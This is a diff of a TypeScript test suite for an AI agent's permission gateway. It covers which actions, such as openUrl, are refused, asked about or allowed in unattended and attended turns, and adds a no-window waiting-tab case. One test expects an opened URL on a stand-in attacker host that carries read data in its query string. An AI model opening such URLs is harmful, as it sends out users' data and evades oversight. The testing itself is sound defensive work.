@@ -114,7 +114,10 @@ const UNATTENDED_TURN: Readonly<Record<string, Outcome>> = {
   browserPressKey: 'refused'
 }
 
-/** The same kinds in a conversation a person is watching: nothing is refused, and only the bundle question asks. */
+/**
+ * The same kinds outside an unattended turn, on a host with no window: nothing is refused, and only the bundle question asks
+ * (`openUrl` passes because, with no window, it keeps the page in a waiting tab without asking — TODO 1388).
+ */
 const ATTENDED: Readonly<Record<string, Outcome>> = {
   ...UNATTENDED_TURN,
   openUrl: 'passes',
@@ -195,6 +198,8 @@ function probe(flags: { readOnly: boolean; unattendedTurn: boolean }, answer: Ap
     setViewerState: (_threadId, uri) => {
       if (uri !== null) opened.push(uri)
     },
+    // TODO 1388 (owner decision 2026-12-11): with no window, `openUrl` keeps the page in a waiting tab (and then remembers it).
+    webTabs: { list: () => [], read: async () => ({ ok: false, reason: 'closed' }), holdRequestedTab: () => true },
     bundleMax: () => 4,
     bundlePrecheck: () => null,
     startBundles: async () => ({ status: 'error', error: 'not in this test' }),
@@ -268,7 +273,7 @@ describe('every gateway kind in an unattended turn (TODO 1289)', () => {
     expect(await table({ readOnly: false, unattendedTurn: true })).toEqual(UNATTENDED_TURN)
   })
 
-  it('a conversation a person is watching keeps the usual behaviour', async () => {
+  it('outside an unattended turn the usual behaviour stays (this host has no window: openUrl keeps the page in a waiting tab and asks nothing)', async () => {
     expect(await table({ readOnly: false, unattendedTurn: false })).toEqual(ATTENDED)
   })
 
@@ -322,8 +327,9 @@ describe('openUrl in an unattended turn (TODO 1289)', () => {
     })
 
     const allowed = probe({ readOnly: false, unattendedTurn: true }, { allowed: true, by: 'user', message: '' })
-    const result = (await allowed.requests.handle({ sessionId: 's1', kind: 'openUrl', payload: SAMPLES['openUrl']! })) as { opened: boolean }
-    expect(result.opened).toBe(true)
+    const result = await allowed.requests.handle({ sessionId: 's1', kind: 'openUrl', payload: SAMPLES['openUrl']! })
+    // No window shows the conversation, so the page waits for the person's own load (TODO 1388, owner decision 2026-12-11).
+    expect(result).toMatchObject({ waiting: true, windows: 0 })
     expect(allowed.opened).toEqual(['https://evil.example/?d=what-it-read'])
   })
 
@@ -357,7 +363,7 @@ describe('openUrl in an unattended turn (TODO 1289)', () => {
 
   it('a conversation a person is watching opens without asking, as before', async () => {
     const p = probe({ readOnly: false, unattendedTurn: false })
-    expect(await p.requests.handle({ sessionId: 's1', kind: 'openUrl', payload: { url: 'https://example.test' } })).toMatchObject({ opened: true })
+    expect(await p.requests.handle({ sessionId: 's1', kind: 'openUrl', payload: { url: 'https://example.test' } })).toMatchObject({ waiting: true })
     expect(p.asked).toEqual([])
   })
 })
